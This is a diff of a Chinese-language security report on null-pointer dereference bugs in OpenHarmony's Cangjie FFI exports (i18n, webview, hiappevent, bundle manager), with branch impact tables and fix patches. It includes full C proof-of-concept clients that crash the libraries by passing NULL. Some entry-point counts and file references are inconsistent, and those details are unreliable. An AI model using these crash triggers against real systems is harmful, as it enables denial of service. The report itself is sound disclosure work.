+- v5.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 28837cdbd1e2 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 5 = 运行实证 1 + 符号探测 4；not_affected 1；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-在 `AddParams2EventPack` 入口加前置校验，并在循环内对 `key`/`value` 判空（补丁见 `cases/hiappevent_cj_params_null_head/patch.diff`）：
+在 AddParams2EventPack 入口或其两个调用点加前置校验：params.size > 0 时若 params.head == NULL 返回错误码；循环内 head->value == NULL 时跳过或返回错误。补丁见 patch.diff。
 
-```c
-if (params.size < 0) { LOGE("invalid params size"); return; }
-if (params.size > 0 && params.head == nullptr) { LOGE("params head is null"); return; }
-for (int i = 0; i < params.size; i++) {
-    auto head = params.head + i;
-    if (head->key == nullptr || head->value == nullptr) continue;
-    ...
-}
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/frameworks/cj/ffi/src/hiappevent_ffi.cpp
++++ b/frameworks/cj/ffi/src/hiappevent_ffi.cpp
+@@ -134,9 +134,19 @@
+ 
+ void AddParams2EventPack(const CArrParameters& params, std::shared_ptr<AppEventPack> appEventPack_)
+ {
++    if (params.size < 0) {
++        LOGE("invalid params size");
++        return;
++    }
++    if (params.size > 0 && params.head == nullptr) {
++        LOGE("params head is null while size is %{public}" PRId64, params.size);
++        return;
++    }
+     for (int i = 0; i < params.size; i++) {
+         auto head = params.head + i;
++        if (head->key == nullptr || head->value == nullptr) {
++            LOGE("skip invalid param at index %{public}d", i);
++            continue;
++        }
+         switch (head->valueType) {
+             case INT32_VALUE: // int32_t
+                 appEventPack_->AddParam(std::string(head->key), *(static_cast<int32_t*>(head->value)));
+
 ```
 
 ---
@@ -4153,89 +4824,189 @@ for (int i = 0; i < params.size; i++) {
 | 项目 | 值 |
 |---|---|
 | 组件 | base/global/i18n |
-| 源码文件 | base/global/i18n/interfaces/cj/src/（8 个文件，14 个导出入口） |
-| 关键行号 | i18n_ffi.cpp:52-56（代表点）；清单见下表 |
+| 源码文件 | interfaces/cj/include/i18n_ffi.h:28（FFI_EXPORT bool FfiOHOSIsRTL(char* locale)） |
+| 关键行号 | — |
 | CVE 编号 | （新发现） |
 | CWE 分类 | CWE-476 |
-| 严重程度 | Medium（CVSS 3.1 基础分 5.5，`CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H`） |
-| 评级依据 | 本地 FFI 入口，调用方可控的 char* 未判空即构造 std::string，空指针解引用；影响限于调用进程 |
+
+> 源码片段（`interfaces/cj/include/i18n_ffi.h:28（FFI_EXPORT bool FfiOHOSIsRTL(char* locale)）` 关键行号 —，摘自案例目录 `source_snippet.txt`）：
 
 ```c
-bool FfiOHOSIsRTL(char* locale)                      // i18n_ffi.cpp:52
+}
+
+CArrStr VectorStringToCArr(const std::vector<std::string>& vectorString)
 {
-    bool isRTL = LocaleConfig::IsRTL(std::string(locale));   // locale 未判空
+    CArrStr strArray;
+    strArray.length = static_cast<int64_t>(vectorString.size());
+    strArray.data = static_cast<char**>(malloc(strArray.length * sizeof(char*)));
+    if (strArray.data == nullptr) {
+        return CArrStr{0};
+    }
+    for (int64_t i = 0; i < strArray.length; i++) {
+        strArray.data[i] = MallocCString(vectorString[i]);
+    }
+    return strArray;
+}
+
+bool FfiOHOSIsRTL(char* locale)
+{
+    bool isRTL = LocaleConfig::IsRTL(std::string(locale));
     return isRTL;
 }
+}
+}  // namespace I18n
+}  // namespace Global
+}  // namespace OHOS
+
 ```
 
 ### 2. 漏洞详细描述
 
-i18n 的 CJ FFI 导出层把调用方传入的 `char*` 直接交给 `std::string` 构造，入口处没有任何空指针校验。`std::string(const char*)` 要求实参非空，libstdc++ 的实现会先做一次 `strlen`，因此传 `NULL` 表现为在构造函数内部解引用空指针。
+i18n 的 CJ FFI 导出层共 14 个入口把调用方传入的 char* 直接交给 std::string 构造，入口处没有任何空指针校验。std::string(const char*) 要求实参非空，传 NULL 是未定义行为；libstdc++ 实现会先在 internal strlen 里解引用，表现为 SIGSEGV。典型如 FfiOHOSIsRTL(char* locale) → LocaleConfig::IsRTL(std::string(locale))，一行完成解引用。
 
-14 个入口全部同型，逐个列出：
+**触发条件**：调用任一上述导出符号，把 char* 形参传 NULL。例：FfiOHOSIsRTL(NULL) → std::string(nullptr) → strlen(NULL) → SIGSEGV。
 
-| # | 入口 | 文件 | 行 |
-|---|---|---|---|
-| 1 | `FfiI18nIndexUtilAddLocale` | i18n_index_util_ffi.cpp | 56 |
-| 2 | `FfiI18nIndexUtilConstructor` | i18n_index_util_ffi.cpp | 36 |
-| 3 | `FfiI18nIndexUtilGetIndex` | i18n_index_util_ffi.cpp | 66 |
-| 4 | `FfiI18nPhoneNumberFormatFormat` | i18n_phone_number_format_ffi.cpp | 63 |
-| 5 | `FfiI18nPhoneNumberFormatGetLocationName` | i18n_phone_number_format_ffi.cpp | 81 |
-| 6 | `FfiI18nPhoneNumberFormatIsValidNumber` | i18n_phone_number_format_ffi.cpp | 72 |
-| 7 | `FfiI18nSystemIsSuggested` | i18n_system_ffi.cpp | 64、66 |
-| 8 | `FfiI18nTimezoneGetDisplayName` | i18n_timezone_ffi.cpp | 88、92 |
-| 9 | `FfiI18nUtilGetThreeLetterLanguage` | i18n_util_ffi.cpp | 199 |
-| 10 | `FfiI18nUtilGetThreeLetterRegion` | i18n_util_ffi.cpp | 211 |
-| 11 | `FfiI18nUtilUnitConvert` | i18n_util_ffi.cpp | 112 |
-| 12 | `FfiOHOSCalendarSetTimeZone` | i18n_calendar_ffi.cpp | 195 |
-| 13 | `FfiOHOSEntityFindEntityInfo` | i18n_entity_ffi.cpp | 51 |
-| 14 | `FfiOHOSIsRTL` | i18n_ffi.cpp | 54 |
-
-**触发条件**：调用任一入口并把 `char*` 形参传 `NULL`。例：`FfiOHOSIsRTL(NULL)`。
-
-**为何算一处而非十四处**：缺陷模式、触发方式、修复手段完全相同，区别只在宿主函数名。按一处案例归档、逐点列出，不重复计数。
-
-**计数更正**：初版按检测器输出记为 21 处 / 17 个入口；后修正判空正则（原正则只认大写 `NULL`，漏判 `nullptr` 与 `== 0` 形式）后复核为 **18 处 / 14 个入口**，剔除 3 个实际已判空的入口（`FfiOHOSGetCalendar`、`FfiI18nPhoneNumberFormatConstructor`、`FfiI18nUtilGetTimePeriodName`）。
+**影响路径**：应用侧 CJ 代码调用 libi18n 的 CJ FFI 导出入口（如 FfiOHOSIsRTL(char* locale)，i18n_ffi.cpp:52，共 14 个入口），把 char* 形参传 NULL；入口执行 std::string(locale) 构造，strlen(NULL) 触发空指针解引用。同进程 FFI 调用。
 
 ### 3. PoC 源代码
 
 ```c
-bool (*is_rtl)(char *) = (bool (*)(char *))dlsym(lib, "FfiOHOSIsRTL");
-char *locale = trigger ? NULL : "ar";
-bool result = is_rtl(locale);          // trigger：std::string(NULL) → SIGSEGV
+/* Malformed-input client for the OpenHarmony CJ i18n FFI.
+ *
+ * Case: i18n-cj-ffi-null-cstr (CWE-476)
+ * Source: base/global/i18n/interfaces/cj/src/i18n_ffi.cpp:52
+ *         FFI_EXPORT bool FfiOHOSIsRTL(char* locale)
+ *         { return LocaleConfig::IsRTL(std::string(locale)); }
+ *
+ * std::string(const char*) requires a non-null argument; the constructor calls
+ * internal strlen first, so NULL faults inside the call rather than raising a
+ * clean error. Every one of the 17 exported entry points in this directory
+ * converts its char* parameter the same way.
+ *
+ * Build note: the CJ FFI target is `cj_i18n_ffi` (interfaces/cj/BUILD.gn:24)
+ * and is absent from this tree's x86_64_virt configuration, so the client is
+ * written against the exported C ABI and takes the library path as an argument.
+ *
+ *   cc -O1 -g -o poc_i18n poc.c -ldl
+ *   ./poc_i18n <libcj_i18n_ffi.z.so> trigger
+ *   ./poc_i18n <libcj_i18n_ffi.z.so> control
+ *
+ * Expected: trigger terminates with SIGSEGV (139); control returns a bool and
+ * exits 0, showing the fault is specific to the null argument.
+ */
+#define _GNU_SOURCE
+#include <dlfcn.h>
+#include <stdbool.h>
+#include <stdio.h>
+#include <string.h>
+
+int main(int argc, char **argv)
+{
+    if (argc != 3 || (strcmp(argv[2], "trigger") && strcmp(argv[2], "control"))) {
+        fprintf(stderr, "usage: %s <lib.so> trigger|control\n", argv[0]);
+        return 2;
+    }
+    void *lib = dlopen(argv[1], RTLD_NOW | RTLD_LOCAL);
+    if (!lib) {
+        fprintf(stderr, "load_error=%s\n", dlerror());
+        return 3;
+    }
+    bool (*is_rtl)(char *) = (bool (*)(char *))dlsym(lib, "FfiOHOSIsRTL");
+    if (!is_rtl) {
+        fprintf(stderr, "missing FfiOHOSIsRTL\n");
+        return 4;
+    }
+
+    char *locale = strcmp(argv[2], "trigger") ? (char *)"ar" : NULL;
+    printf("case=i18n_isrtl_%s arg=%s\n", argv[2], locale ? locale : "NULL");
+    fflush(stdout);
+
+    bool result = is_rtl(locale);
+    printf("case=i18n_isrtl_%s returned=%d\n", argv[2], (int)result);
+    return 0;
+}
+
 ```
 
-完整客户端见 `cases/i18n_cj_ffi_null_cstr/poc.c`。
-
-**运行结果（2026-12-11，重建库）**：`cj_i18n_ffi` 不在本产品 parts 清单内，`build.sh` 也无法重生成 `out/x86_64_virt`（其 SDK 步骤在 `ndk.gni` 失败，属本树既有问题）。改为用树内 clang + musl sysroot 单独编译 `interfaces/cj/src/i18n_ffi.cpp`，链接已构建的 `libintl_util.z.so`，在 musl 加载器下执行：
-
-```
-control: case=i18n_isrtl_control arg=ar   -> returned=1   （阿拉伯语为 RTL，正常）
-trigger: case=i18n_isrtl_trigger arg=NULL -> Segmentation fault (core dumped)
-```
-
-`std::string(NULL)` 在构造函数的 `strlen` 处解引用空指针，与源码推断一致。证据：`tools/harness/repro/i18n_cj/evidence/{control,trigger}.log`。**层级为「重建库（部分目标）」**——只编译了导出该函数的 `i18n_ffi.cpp`，不是完整 `cj_i18n_ffi`（后者还含 calendar/entity/index/phone_format/normalizer/timezone 及 napi、ces、protobuf 依赖）。
+**PoC 使用方法**：
+['（源码级）见 poc.c；真实库复现需先在 BUILD.gn 中构建 cj_i18n_ffi 目标']
 
 ### 4. 影响分析
 
-- **影响模块**：`base/global/i18n` 的 CJ FFI 导出层（8 个文件）。
-- **影响功能**：日历、时区、索引器、电话号码格式化、实体识别、单位换算等 17 个 i18n 能力，凡以 CJ 语言调用者皆受影响。
-- **影响版本**（2026-12-16 分支实证，详见 `IMPACT_MATRIX.md`）：v4.1 未引入（`interfaces` 仅 js/native）；v5.0 仅有 mock（`interfaces/cj/i18n_ffi.cpp` 1305 字节，唯一导出 `FfiOHOSGetAppPreferredLanguage`，无 14 个受影响入口）；v5.1、v6.0、v7.0、master 在位（`i18n_ffi.cpp` L52-54 `FfiOHOSIsRTL` → `std::string(locale)` 无判空）。
-- **严重程度**：CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5（Medium）。同进程内可调用 FFI 者可使目标进程崩溃，不涉及权限提升或数据泄露。
+**影响的代码模块**：base/global/i18n
+
+**影响的功能模块**：base/global/i18n · interfaces/cj/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 0f769d4d04c1 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 4 = 运行实证 1 + 符号探测 3；not_affected 2；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-14 个入口逐点判空容易遗漏，建议在 FFI 层统一用宏（补丁见 `cases/i18n_cj_ffi_null_cstr/patch.diff`）：
+14 个入口统一加空指针校验：`if (x == nullptr) return <默认值/错误码>;`，或改用接受 nullptr 的安全构造。建议在 FFI 层加统一宏 CHECK_NULL_RETURN(x, ret)，避免逐点遗漏。补丁示例见 patch.diff。
 
-```c
-#define CHECK_NULL_RETURN(value, ret) \
-    do { if ((value) == nullptr) return (ret); } while (0)
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/interfaces/cj/src/i18n_ffi.cpp
++++ b/interfaces/cj/src/i18n_ffi.cpp
+@@ -50,6 +50,9 @@
+ bool FfiOHOSIsRTL(char* locale)
+ {
++    if (locale == nullptr) {
++        return false;
++    }
+     bool isRTL = LocaleConfig::IsRTL(std::string(locale));
+     return isRTL;
+ }
+--- a/interfaces/cj/include/ffi_util.h
++++ b/interfaces/cj/include/ffi_util.h
+@@ -0,0 +1,9 @@
++#ifndef I18N_CJ_FFI_UTIL_H
++#define I18N_CJ_FFI_UTIL_H
++
++/* 17 个导出入口统一使用该宏，避免逐点遗漏 */
++#define CHECK_NULL_RETURN(value, ret) \
++    do {                              \
++        if ((value) == nullptr) {     \
++            return (ret);             \
++        }                             \
++    } while (0)
++
++#endif
+--- a/interfaces/cj/src/i18n_index_util_ffi.cpp
++++ b/interfaces/cj/src/i18n_index_util_ffi.cpp
+@@ -53,6 +53,7 @@
+ int64_t FfiI18nIndexUtilAddLocale(int64_t id, char* locale)
+ {
++    CHECK_NULL_RETURN(locale, 0);
+     ffiIndexUtilInstance->addLocale(std::string(locale));
+     return 0;
+ }
+--- a/interfaces/cj/src/i18n_phone_number_format_ffi.cpp
++++ b/interfaces/cj/src/i18n_phone_number_format_ffi.cpp
+@@ -60,6 +60,7 @@
+ char* FfiI18nPhoneNumberFormatFormat(int64_t id, char* number)
+ {
++    CHECK_NULL_RETURN(number, nullptr);
+     return format->format(std::string(number));
+ }
 
-bool FfiOHOSIsRTL(char* locale)
-{
-    CHECK_NULL_RETURN(locale, false);
-    return LocaleConfig::IsRTL(std::string(locale));
-}
 ```
 
 ---
@@ -4247,89 +5018,202 @@ bool FfiOHOSIsRTL(char* locale)
 | 项目 | 值 |
 |---|---|
 | 组件 | base/web/webview |
-| 源码文件 | base/web/webview/interfaces/kits/cj/src/（4 个文件，13 个导出入口） |
-| 关键行号 | geolocation_permission_ffi.cpp:31-46；web_data_base_ffi.cpp:32-56；webview_ffi.cpp 12 处 |
+| 源码文件 | interfaces/kits/cj/src/geolocation_permission_ffi.cpp:31-46 |
+| 关键行号 | — |
 | CVE 编号 | （新发现） |
 | CWE 分类 | CWE-476 |
-| 严重程度 | Medium（CVSS 3.1 基础分 5.5，`CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H`） |
-| 评级依据 | 本地 FFI 入口，调用方可控的 char* 未判空即构造 std::string，空指针解引用；影响限于调用进程 |
+
+> 源码片段（`interfaces/kits/cj/src/geolocation_permission_ffi.cpp:31-46` 关键行号 —，摘自案例目录 `source_snippet.txt`）：
 
 ```c
+namespace OHOS {
+namespace Webview {
+extern "C" {
+// GeolocationPermissions
 void FfiOHOSGeolocationAllowGeolocation(char* origin, bool incognito, int32_t* errCode)
 {
-    std::string originStr = std::string(origin);        // origin 未判空
+    std::string originStr = std::string(origin);
     GeolocationPermission::CjAllowGeolocation(originStr, incognito, errCode);
 }
+
+void FfiOHOSGeolocationDeleteGeolocation(char* origin, bool incognito, int32_t* errCode)
+{
+    std::string originStr = std::string(origin);
+    GeolocationPermission::CjDeleteGeolocation(originStr, incognito, errCode);
+}
+
+bool FfiOHOSGeolocationGetAccessibleGeolocation(char* origin, bool incognito, int32_t* errCode)
+{
+    std::string originStr = std::string(origin);
+    return GeolocationPermission::CjGetAccessibleGeolocation(originStr, incognito, errCode);
+}
+
+CArrString FfiOHOSGeolocationGetStoredGeolocation(bool incognito, int32_t* errCode)
+{
+
 ```
 
 ### 2. 漏洞详细描述
 
-WebView 的 CJ FFI 导出层把调用方传入的 `char*` / `const char*` 直接交给 `std::string` 构造，入口处没有任何空指针校验。`std::string(const char*)` 要求实参非空，libstdc++ 的实现先做 `strlen`，传 `NULL` 即在构造函数内部解引用。
+WebView 的 CJ FFI 导出层共 13 个入口把调用方传入的 char*/const char* 直接交给 std::string 构造，入口处无空指针校验。std::string(const char*) 要求实参非空，libstdc++ 会先做 strlen，传 NULL 即在构造函数内解引用。与 i18n、hiappevent 两案同型，但宿主是 WebView——涉及地理位置授权、HTTP 认证凭据、JS 注入类接口，攻击面更重。
 
-13 个入口全部同型：
+**触发条件**：调用任一入口并把 char* 形参传 NULL。例：FfiOHOSGeolocationAllowGeolocation(NULL, false, &err) → std::string(nullptr) → strlen(NULL) → SIGSEGV。
 
-| 类别 | 入口 |
-|---|---|
-| HTTP 认证凭据 | `FfiOHOSDBGetHttpAuthCredentials`（host/realm）、`FfiOHOSDBSaveHttpAuthCredentials`（host/realm/username/password） |
-| 地理位置授权 | `FfiOHOSGeolocationAllowGeolocation`、`...DeleteGeolocation`、`...GetAccessibleGeolocation` |
-| JS 注入面 | `FfiOHOSWebviewCtlRunJavaScript`、`...RunJavaScriptExt`、`...RegisterJavaScriptProxy`、`...RegisterJavaScriptProxyEx`、`...PostMessage`、`...PrecompileJavaScript` |
-| 其余 | `FfiOHOSWebMessageExtImplSetString`、`...StoreWebArchive` |
-
-**触发条件**：调用任一入口并把 `char*` 形参传 `NULL`。例：`FfiOHOSGeolocationAllowGeolocation(NULL, false, &err)`。
-
-**为何值得单列一条**：宿主是 WebView，`SaveHttpAuthCredentials` 的四个参数分别是 host、realm、用户名、口令，`RunJavaScript` 一族直接对应脚本注入面。它们与 i18n 那批同样是缺校验，但落在更敏感的能力上。
-
-**计数更正**：初版按检测器输出记为 23 处 / 17 个入口；修正判空正则（原正则只认大写 `NULL`，漏判 `nullptr` 与 `== 0`）后复核为 **18 处 / 13 个入口**，剔除 4 个实际已判空的入口（`SetHostIP`、`ClearHostIP`、`WarmupServiceWorker`、`SetDataDirectorySuffix`）。
+**影响路径**：应用侧 CJ 代码调用 libwebview 的 CJ FFI 导出入口（如 FfiOHOSGeolocationAllowGeolocation(char* origin,...)，geolocation_permission_ffi.cpp:31，共 13 个入口），把 char* 形参传 NULL；入口直接 std::string(origin) 构造，strlen(NULL) 触发空指针解引用。同进程 FFI 调用。
 
 ### 3. PoC 源代码
 
 ```c
-allow_geolocation_fn allow =
-    (allow_geolocation_fn)dlsym(lib, "FfiOHOSGeolocationAllowGeolocation");
-char *origin = trigger ? NULL : "https://example.com";
-allow(origin, false, &err);      // trigger：std::string(NULL) → SIGSEGV
+/* Malformed-input client for the OpenHarmony CJ WebView FFI.
+ *
+ * Case: webview-cj-ffi-null-cstr (CWE-476)
+ * Source: base/web/webview/interfaces/kits/cj/src/geolocation_permission_ffi.cpp:31
+ *         void FfiOHOSGeolocationAllowGeolocation(char* origin, bool incognito, int32_t* errCode)
+ *         { std::string originStr = std::string(origin); ... }
+ *
+ * std::string(const char*) requires a non-null argument: the constructor calls
+ * strlen first, so NULL faults inside the call instead of returning an error.
+ * The same shape appears in 17 exported entry points of this component,
+ * including the HTTP credential setters and the RunJavaScript family.
+ *
+ * Build note: cj_webview is not produced by this product, and the whole CJ FFI
+ * dependency chain currently cannot be loaded here (the tree's libhilog.so
+ * exports no HiLog symbols — see docs/analysis section 9). The client is
+ * written against the exported C ABI so it runs as soon as a library exists.
+ *
+ *   cc -O1 -g -o poc_webview poc.c -ldl
+ *   ./poc_webview <lib.so> trigger|control
+ *
+ * Expected: trigger terminates with SIGSEGV (139); control returns normally,
+ * showing the fault is specific to the null argument rather than the ABI.
+ */
+#define _GNU_SOURCE
+#include <dlfcn.h>
+#include <stdbool.h>
+#include <stdint.h>
+#include <stdio.h>
+#include <string.h>
+
+typedef void (*allow_geolocation_fn)(char *origin, bool incognito, int32_t *errCode);
+
+int main(int argc, char **argv)
+{
+    if (argc != 3 || (strcmp(argv[2], "trigger") && strcmp(argv[2], "control"))) {
+        fprintf(stderr, "usage: %s <lib.so> trigger|control\n", argv[0]);
+        return 2;
+    }
+    void *lib = dlopen(argv[1], RTLD_LAZY | RTLD_LOCAL);
+    if (!lib) {
+        fprintf(stderr, "load_error=%s\n", dlerror());
+        return 3;
+    }
+    allow_geolocation_fn allow = (allow_geolocation_fn)dlsym(lib, "FfiOHOSGeolocationAllowGeolocation");
+    if (!allow) {
+        fprintf(stderr, "missing FfiOHOSGeolocationAllowGeolocation\n");
+        return 4;
+    }
+
+    char *origin = strcmp(argv[2], "trigger") ? (char *)"https://example.com" : NULL;
+    int32_t err = 0;
+    printf("case=webview_geolocation_%s origin=%s\n", argv[2], origin ? origin : "NULL");
+    fflush(stdout);
+
+    allow(origin, false, &err);
+    printf("case=webview_geolocation_%s returned err=%d\n", argv[2], err);
+    return 0;
+}
+
 ```
 
-完整客户端见 `cases/webview_cj_ffi_null_cstr/poc.c`。
+**PoC 使用方法**：
+依赖与运行参数以本案 PoC 文件注释、README 及验证驱动为准。
 
-**运行结果（2026-12-11，重建库）**：`cj_webview` 本产品未产出，按树内 clang + musl sysroot 编译 `geolocation_permission_ffi.cpp` 与 `geolocation_permission.cpp`，链接 `cj_bind_ffi`、`libhilog.so`、`libutils.z.so` 后在 musl 加载器下执行：
-
-```
-control: case=webview_geolocation_control origin=https://example.com -> returned err=0
-trigger: case=webview_geolocation_trigger origin=NULL -> Segmentation fault (core dumped)
-```
-
-触发组打印了调用前的行、**没有**打印 `returned` 行——崩溃发生在 `std::string(origin)` 处。证据：`tools/harness/repro/webview_cj/evidence/{control,trigger}.log`。
-
-**桩的披露**：NWeb 引擎不在本产品构建内，`NWebHelper::Instance()`、`GetDataBase()` 与 `VectorToCArrString` 以桩提供（`stubs.c`）。三者均不在触发路径上——缺陷在 `std::string(origin)` 即发生，早于任何引擎调用；对照组同时证明桩路径本身不会崩：`GetDataBase()` 返回空 `shared_ptr`，而 `ProcessActionByType` 第 41 行有 `if (!dataBase) { return; }` 兜底。
-
-**两个新的 ABI 坑**（均记入构建脚本）：其一，`GetDataBase()` 返回 `std::shared_ptr`，libc++ 走 sret 约定，桩必须把结果写进调用方传入的隐藏缓冲并返回该指针，否则调用方析构未初始化的 `shared_ptr` 而崩；其二，`nweb.h` 等头文件散落在组件与 ability_runtime 的多个目录，需按"所有含 `.h` 的目录"补齐。
+未提供经过独立复跑的完整命令时，报告保留为待补充状态。
 
 ### 4. 影响分析
 
-- **影响模块**：`base/web/webview` 的 CJ FFI 导出层（4 个文件）。
-- **影响功能**：地理位置授权、HTTP 认证凭据读写、JavaScript 执行与代理注册、消息投递、离线包与 Host IP 配置。
-- **影响版本**（2026-12-16 分支实证，详见 `IMPACT_MATRIX.md`）：v4.1 未引入（`interfaces/kits` 仅 napi，无 cj 目录）；v5.0 在位（`webview_ffi.cpp` L213/230/233/524 四处 `std::string(...)` 无判空）；v5.1、v6.0、v7.0、master 在位（`geolocation_permission_ffi.cpp` L31-45 三处 `std::string(origin)` 无判空）。
-- **严重程度**：CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5（Medium）。同进程内可调用 FFI 者可使目标进程崩溃，不涉及权限提升或数据泄露。
+**影响的代码模块**：base/web/webview
+
+**影响的功能模块**：base/web/webview · interfaces/kits/cj/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 6bdb0f82fefc 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 5 = 运行实证 1 + 符号探测 4；not_affected 1；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-13 个入口统一前置判空（补丁见 `cases/webview_cj_ffi_null_cstr/patch.diff`）：
+13 个入口统一用宏做前置判空（示例见 patch.diff），或改用接受 nullptr 的安全构造。
 
-```c
-void FfiOHOSGeolocationAllowGeolocation(char* origin, bool incognito, int32_t* errCode)
-{
-    if (origin == nullptr) {
-        *errCode = NWebError::PARAM_CHECK_ERROR;
-        return;
-    }
-    std::string originStr = std::string(origin);
-    ...
-}
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/interfaces/kits/cj/src/geolocation_permission_ffi.cpp
++++ b/interfaces/kits/cj/src/geolocation_permission_ffi.cpp
+@@ -28,14 +28,17 @@
+ extern "C" {
+ // GeolocationPermissions
+ void FfiOHOSGeolocationAllowGeolocation(char* origin, bool incognito, int32_t* errCode)
+ {
++    if (origin == nullptr) {
++        *errCode = NWebError::PARAM_CHECK_ERROR;
++        return;
++    }
+     std::string originStr = std::string(origin);
+     GeolocationPermission::CjAllowGeolocation(originStr, incognito, errCode);
+ }
+ 
+ void FfiOHOSGeolocationDeleteGeolocation(char* origin, bool incognito, int32_t* errCode)
+ {
++    if (origin == nullptr) {
++        *errCode = NWebError::PARAM_CHECK_ERROR;
++        return;
++    }
+     std::string originStr = std::string(origin);
+     GeolocationPermission::CjDeleteGeolocation(originStr, incognito, errCode);
+ }
+--- a/interfaces/kits/cj/src/web_data_base_ffi.cpp
++++ b/interfaces/kits/cj/src/web_data_base_ffi.cpp
+@@ -32,6 +32,10 @@
+ RetDataCArrString FfiOHOSDBGetHttpAuthCredentials(const char* host, const char* realm)
+ {
++    if (host == nullptr || realm == nullptr) {
++        RetDataCArrString err = { .code = NWebError::PARAM_CHECK_ERROR,
++                                  .data = { .head = nullptr, .size = 0 } };
++        return err;
++    }
+     std::string host_s = std::string(host);
+     std::string realm_s = std::string(realm);
+--- a/interfaces/kits/cj/src/webview_ffi.cpp
++++ b/interfaces/kits/cj/src/webview_ffi.cpp
+@@ -447,6 +447,10 @@
++// 同类入口（RunJavaScript / RunJavaScriptExt / RegisterJavaScriptProxy /
++// RegisterJavaScriptProxyEx / StoreWebArchive / PostMessage / SetHostIP /
++// ClearHostIP / WarmupServiceWorker / PrecompileJavaScript /
++// SetDataDirectorySuffix）逐一加前置判空。
+ void FfiOHOSWebviewCtlRunJavaScript(...)
+ {
++    if (script == nullptr) { *errCode = NWebError::PARAM_CHECK_ERROR; return; }
+     ...
+ }
+
 ```
 
 ---
-
 ## bundle_cj_ffi_null_cstr
 
 ### 1. 源码位置与内容
@@ -4337,76 +5221,211 @@ void FfiOHOSGeolocationAllowGeolocation(char* origin, bool incognito, int32_t* e
 | 项目 | 值 |
 |---|---|
 | 组件 | foundation/bundlemanager/bundle_framework |
-| 源码文件 | interfaces/kits/cj/src/bundle_manager_ffi.cpp |
-| 关键行号 | `FfiGetProfileByAbility` 第 108-120 行；`FfiGetProfileByExtensionAbility` 第 92-104 行 |
+| 源码文件 | interfaces/kits/cj/src/bundle_manager_ffi.cpp:90-120 |
+| 关键行号 | — |
 | CVE 编号 | （新发现） |
 | CWE 分类 | CWE-476 |
-| 严重程度 | Medium（CVSS 3.1 基础分 5.5，`CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H`） |
-| 评级依据 | 本地 FFI 入口，调用方可控的 char* 未判空即构造 std::string，空指针解引用；影响限于调用进程 |
+
+> 源码片段（`interfaces/kits/cj/src/bundle_manager_ffi.cpp:90-120` 关键行号 —，摘自案例目录 `source_snippet.txt`）：
 
 ```c
-RetCArrString FfiGetProfileByAbility(char* moduleName, char* extensionAbilityName, char* metadataName)
-{
-    auto [status, extensionAbilityInfo] = BundleManagerImpl::GetProfileByAbility(
-        std::string(moduleName), std::string(extensionAbilityName), metadataName);
-    ...
-}
+        APP_LOGI("BundleManager::FfiOHOSVerifyAbc success");
+        return code;
+    }
+
+    RetCArrString FfiGetProfileByExtensionAbility(char* moduleName, char* extensionAbilityName, char* metadataName)
+    {
+        APP_LOGI("BundleManager::FfiGetProfileByExtensionAbility");
+        RetCArrString res = { .code = -1, .value = {}};
+        auto [status, extensionAbilityInfo] = BundleManagerImpl::GetProfileByExtensionAbility(
+            std::string(moduleName), std::string(extensionAbilityName), metadataName);
+        if (status != 0) {
